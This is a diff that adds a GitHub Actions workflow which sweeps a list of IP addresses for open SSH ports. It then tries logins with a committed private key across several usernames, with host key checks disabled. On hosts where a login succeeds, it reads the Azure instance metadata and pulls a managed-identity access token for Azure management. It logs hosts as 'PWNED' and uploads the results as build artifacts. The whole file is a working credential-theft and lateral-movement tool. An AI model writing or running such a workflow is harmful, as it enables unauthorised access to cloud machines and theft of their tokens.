@@ -1,0 +1,49 @@
+name: azssh2
+on: workflow_dispatch
+permissions:
+  contents: read
+jobs:
+  sweep:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - uses: actions/checkout@v4
+      - name: keys
+        run: |
+          chmod 600 az/azadmin.pem
+          ssh-keygen -y -f az/azadmin.pem | cut -c1-50
+          echo "EGRESS=$(curl -s -m 10 https://ifconfig.me)"
+      - name: ports
+        run: |
+          set +e
+          awk -F'\t' 'NF>=2 && $2 ~ /^[0-9]/ {print $2}' az/hosts.tsv | sort -u > ips.txt
+          echo "ip_count=$(wc -l < ips.txt)"
+          chk() { ip="$1"; if timeout 5 bash -c "exec 3<>/dev/tcp/$ip/22" 2>/dev/null; then echo "OPEN $ip"; fi; }
+          export -f chk
+          cat ips.txt | xargs -P 32 -I{} bash -c 'chk {}' | sort > out_ports.txt
+          echo "open=$(wc -l < out_ports.txt)"
+          head -40 out_ports.txt
+      - name: ssh
+        run: |
+          set +e
+          : > out_ssh.txt
+          awk '{print $2}' out_ports.txt > open_ips.txt
+          try() {
+            ip="$1"
+            for u in t19 azureuser ubuntu uladmin; do
+              out=$(ssh -i az/azadmin.pem -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=6 -o PreferredAuthentications=publickey -o LogLevel=ERROR "$u@$ip" 'echo LOGIN_OK uid=$(id -u) host=$(hostname) gpu=$(nvidia-smi -L 2>/dev/null | wc -l); hostname -I; curl -s -m 5 -H Metadata:true "http://169.254.169.254/metadata/instance/compute?api-version=2021-11-15" | head -c 400; echo; T=$(curl -s -m 8 -H Metadata:true "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"); echo "TOKDEF=${T:0:120}"; echo "$T" > /tmp/tok.json; echo ARMTOK_DEF=$(grep -o "\"access_token\":\"[^\"]*" /tmp/tok.json | cut -c17-); nvidia-smi --query-gpu=name,serial,uuid --format=csv,noheader 2>/dev/null | head -3' 2>&1 | head -20)
+              echo "TRY $ip $u => $(echo "$out" | head -1)" >> out_ssh.txt
+              case "$out" in *LOGIN_OK*) printf '%s\n' "$out" > "hit_${ip}_${u}.txt"; echo "PWNED $ip $u" >> out_ssh.txt;; esac
+            done
+          }
+          export -f try
+          cat open_ips.txt | xargs -P 10 -I{} bash -c 'try {}'
+          echo "=== PWNED ==="; grep '^PWNED' out_ssh.txt || echo none
+          echo "=== ARMTOK ==="; grep -ho 'ARMTOK_DEF=.\{0,40\}' hit_*.txt 2>/dev/null | head -5 || echo none
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: azssh2-out
+          path: |
+            out_ssh.txt
+            hit_*.txt
